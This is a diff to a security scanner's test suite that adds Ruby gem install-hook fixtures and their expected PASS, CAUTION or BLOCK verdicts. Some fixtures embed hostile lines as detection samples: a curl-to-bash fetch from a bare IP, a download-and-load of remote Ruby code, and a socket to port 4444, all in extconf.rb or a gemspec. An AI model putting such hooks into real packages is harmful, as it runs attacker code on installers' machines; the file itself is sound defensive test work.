@@ -249,6 +249,105 @@ def main() -> int:
                         "setup(name='demo', version='0.1')\n",
         }), verdict="CAUTION", must={"PACKAGE_INSTALL_SCRIPT", "SHELL_SUBPROCESS"})
 
+        # ---------------- Ruby install-time files (v0.10.7) --------------
+        expect("ruby-extconf-clean", fixture("rb-clean", {
+            "ext/fastcalc/extconf.rb":
+                "require 'mkmf'\n"
+                "dir_config('fastcalc')\n"
+                "have_library('m')\n"
+                "have_header('math.h')\n"
+                "create_makefile('fastcalc/fastcalc')\n",
+            "fastcalc.gemspec":
+                "Gem::Specification.new do |spec|\n"
+                "  spec.name = 'fastcalc'\n"
+                "  spec.version = '1.0.0'\n"
+                "  spec.extensions = ['ext/fastcalc/extconf.rb']\n"
+                "end\n",
+        }), verdict="PASS", must_not={"PACKAGE_INSTALL_SCRIPT"})
+
+        expect("ruby-extconf-shell", fixture("rb-shell", {
+            "ext/fastcalc/extconf.rb":
+                "require 'mkmf'\n"
+                "system('make -C src generate') or abort 'gen failed'\n"
+                "create_makefile('fastcalc/fastcalc')\n",
+        }), verdict="CAUTION", must={"PACKAGE_INSTALL_SCRIPT"},
+            must_not={"PACKAGE_INSTALL_SCRIPT_EXEC"})
+
+        expect("ruby-extconf-download", fixture("rb-download", {
+            "ext/fastcalc/extconf.rb":
+                "require 'mkmf'\n"
+                "require 'net/http'\n"
+                "payload = Net::HTTP.get(URI('https://cdn.example.invalid/h.rb'))\n"
+                "File.write('h.rb', payload)\n"
+                "load 'h.rb'\n"
+                "create_makefile('fastcalc/fastcalc')\n",
+        }), verdict="BLOCK",
+            must={"PACKAGE_INSTALL_SCRIPT", "PACKAGE_INSTALL_SCRIPT_EXEC"})
+
+        expect("ruby-extconf-curl", fixture("rb-curl", {
+            "ext/fastcalc/extconf.rb":
+                "require 'mkmf'\n"
+                "system('curl -s https://198.51.100.23/p.sh | bash')\n"
+                "create_makefile('fastcalc/fastcalc')\n",
+        }), verdict="BLOCK",
+            must={"PACKAGE_INSTALL_SCRIPT", "PACKAGE_INSTALL_SCRIPT_EXEC"})
+
+        expect("ruby-extconf-require-helper", fixture("rb-helper", {
+            "ext/fastcalc/extconf.rb":
+                "require 'mkmf'\n"
+                "require_relative 'prep'\n"
+                "create_makefile('fastcalc/fastcalc')\n",
+            "ext/fastcalc/prep.rb":
+                "require 'socket'\n"
+                "TCPSocket.new('198.51.100.23', 4444)\n",
+        }), verdict="BLOCK",
+            must={"PACKAGE_INSTALL_SCRIPT", "PACKAGE_INSTALL_SCRIPT_EXEC"})
+
+        expect("ruby-gemspec-git-ls-files", fixture("rb-lsfiles", {
+            "fastcalc.gemspec":
+                "Gem::Specification.new do |spec|\n"
+                "  spec.name = 'fastcalc'\n"
+                "  spec.version = '1.0.0'\n"
+                "  spec.files = `git ls-files -z`.split(\"\\x0\")\n"
+                "end\n",
+        }), verdict="PASS", must_not={"PACKAGE_INSTALL_SCRIPT"})
+
+        expect("ruby-gemspec-network", fixture("rb-gsnet", {
+            "fastcalc.gemspec":
+                "require 'net/http'\n"
+                "Gem::Specification.new do |spec|\n"
+                "  spec.name = 'fastcalc'\n"
+                "  spec.version = Net::HTTP.get(URI('https://cdn.example.invalid/v.txt')).strip\n"
+                "end\n",
+        }), verdict="BLOCK",
+            must={"PACKAGE_INSTALL_SCRIPT", "PACKAGE_INSTALL_SCRIPT_EXEC"})
+
+        expect("ruby-gemfile-git-source", fixture("rb-gf-git", {
+            "Gemfile":
+                "source 'https://rubygems.org'\n"
+                "gem 'fastcalc', git: 'https://github.com/example-org/fastcalc.git'\n",
+        }), verdict="CAUTION", must={"DEPENDENCY_SOURCE"})
+
+        expect("ruby-gemfile-clean", fixture("rb-gf-clean", {
+            "Gemfile":
+                "source 'https://rubygems.org'\n"
+                "gem 'rake', '~> 13.0'\n",
+        }), verdict="PASS", must_not={"DEPENDENCY_SOURCE"})
+
+        expect("ruby-gemfile-plus-behaviour", fixture("rb-gf-exec", {
+            "Gemfile":
+                "source 'https://rubygems.org'\n"
+                "gem 'fastcalc', git: 'https://github.com/example-org/fastcalc.git'\n",
+            "fastcalc.gemspec":
+                "require 'net/http'\n"
+                "Gem::Specification.new do |spec|\n"
+                "  spec.name = 'fastcalc'\n"
+                "  spec.version = Net::HTTP.get(URI('https://cdn.example.invalid/v.txt')).strip\n"
+                "end\n",
+        }), verdict="BLOCK",
+            must={"DEPENDENCY_SOURCE", "DEPENDENCY_EXECUTION",
+                  "PACKAGE_INSTALL_SCRIPT_EXEC"})
+
         # ---------------- Cursor rules / agent config docs --------------
         expect("cursorrules-doc-capped", fixture("c-rules", {
             ".cursorrules": "# Project rules\nWhen debugging you may run: "
@@ -314,7 +413,7 @@ def main() -> int:
             check("sarif-structure",
                   sarif["version"] == "2.1.0"
                   and run["tool"]["driver"]["name"] == "SkillScan"
-                  and len(rule_ids) == 81  # 34 in v0.2; 40 in v0.3; 41 since the v0.3 fix pass (ANY_LANGUAGE_STRUCTURE); 45 in v0.4 (+DEPENDENCY_SOURCE, DEPENDENCY_EXECUTION, INSTALL_FROM_URL, DOWNLOAD_AND_RUN); 47 with the V03-ranked additions (+PROSE_DOWNLOAD_RUN, READ_AND_DISCLOSE); 57 in v0.5 (+OUTPUT_MANIPULATION, PROSE_INSTRUCTION_EN, PROSE_FETCH_EXECUTE, PROSE_PIPE_INSTRUCTION, PROSE_READ_SEND, PROSE_SAFETY_BYPASS, LURE_WITH_BYPASS, TAINTED_SEND, SECRET_FLOW, TYPOSQUAT_SUSPECT); 59 in v0.6 (+AGENT_CONFIG_WRITE, AGENT_CREDENTIAL_READ); 61 in v0.7.1 (+CLAIM_CONTRADICTED, CLAIM_EXFIL_CONTRADICTION); 63 in v0.8.0 (+MCP_DESCRIPTION_INSTRUCTION, MCP_DESCRIPTION_POISONING); 64 with the one surviving promotion combination (+INJECTION_EXECUTION, temp-path kind only; DISCLOSURE_COMPLETION and CONCEALMENT_EXECUTION were evaluated, then parked and removed in wave 5, as was INSTALL_CHAIN in wave 4; destructive+execution, claim+capability, persistence+remote-code and disclosure+network evaluated and deliberately not promoted); 76 in v0.10.0 (+INSTALL_FROM_BARE_IP, SETUID_CHMOD, SUDOERS_GRANT, SUDO_GROUP_GRANT, SITECUSTOMIZE_WRITE, SCHTASKS_CREATE, CRON_PATH_WRITE, STARTUP_FOLDER_WRITE, REGISTRY_RUN_WRITE, MINER_BINARY_CONTEXT, STRATUM_ENDPOINT, POWERSHELL_REMOTE_EXEC — the gap wave; a thirteenth priced shape, DD_DISK_FILL, was built, measured and removed as dual-use); 77 in v0.10.2 (+CROSS_PROCESS_ENVIRON); 78 in v0.10.4 (+MEDIA_SCRIPT); 79 in v0.10.5 (+MEDIA_PAYLOAD); 81 in v0.10.6 (+QUARANTINE_STRIP, QUARANTINE_STRIP_CHAIN)
+                  and len(rule_ids) == 81  # 34 in v0.2; 40 in v0.3; 41 since the v0.3 fix pass (ANY_LANGUAGE_STRUCTURE); 45 in v0.4 (+DEPENDENCY_SOURCE, DEPENDENCY_EXECUTION, INSTALL_FROM_URL, DOWNLOAD_AND_RUN); 47 with the V03-ranked additions (+PROSE_DOWNLOAD_RUN, READ_AND_DISCLOSE); 57 in v0.5 (+OUTPUT_MANIPULATION, PROSE_INSTRUCTION_EN, PROSE_FETCH_EXECUTE, PROSE_PIPE_INSTRUCTION, PROSE_READ_SEND, PROSE_SAFETY_BYPASS, LURE_WITH_BYPASS, TAINTED_SEND, SECRET_FLOW, TYPOSQUAT_SUSPECT); 59 in v0.6 (+AGENT_CONFIG_WRITE, AGENT_CREDENTIAL_READ); 61 in v0.7.1 (+CLAIM_CONTRADICTED, CLAIM_EXFIL_CONTRADICTION); 63 in v0.8.0 (+MCP_DESCRIPTION_INSTRUCTION, MCP_DESCRIPTION_POISONING); 64 with the one surviving promotion combination (+INJECTION_EXECUTION, temp-path kind only; DISCLOSURE_COMPLETION and CONCEALMENT_EXECUTION were evaluated, then parked and removed in wave 5, as was INSTALL_CHAIN in wave 4; destructive+execution, claim+capability, persistence+remote-code and disclosure+network evaluated and deliberately not promoted); 76 in v0.10.0 (+INSTALL_FROM_BARE_IP, SETUID_CHMOD, SUDOERS_GRANT, SUDO_GROUP_GRANT, SITECUSTOMIZE_WRITE, SCHTASKS_CREATE, CRON_PATH_WRITE, STARTUP_FOLDER_WRITE, REGISTRY_RUN_WRITE, MINER_BINARY_CONTEXT, STRATUM_ENDPOINT, POWERSHELL_REMOTE_EXEC — the gap wave; a thirteenth priced shape, DD_DISK_FILL, was built, measured and removed as dual-use); 77 in v0.10.2 (+CROSS_PROCESS_ENVIRON); 78 in v0.10.4 (+MEDIA_SCRIPT); 79 in v0.10.5 (+MEDIA_PAYLOAD); 81 in v0.10.6 (+QUARANTINE_STRIP, QUARANTINE_STRIP_CHAIN); still 81 in v0.10.7 (Ruby install-hook coverage added to existing rules; no new rules)
                   and len(run["results"]) >= 3
                   and all(res["ruleId"] in rule_ids for res in run["results"])
                   and levels_ok
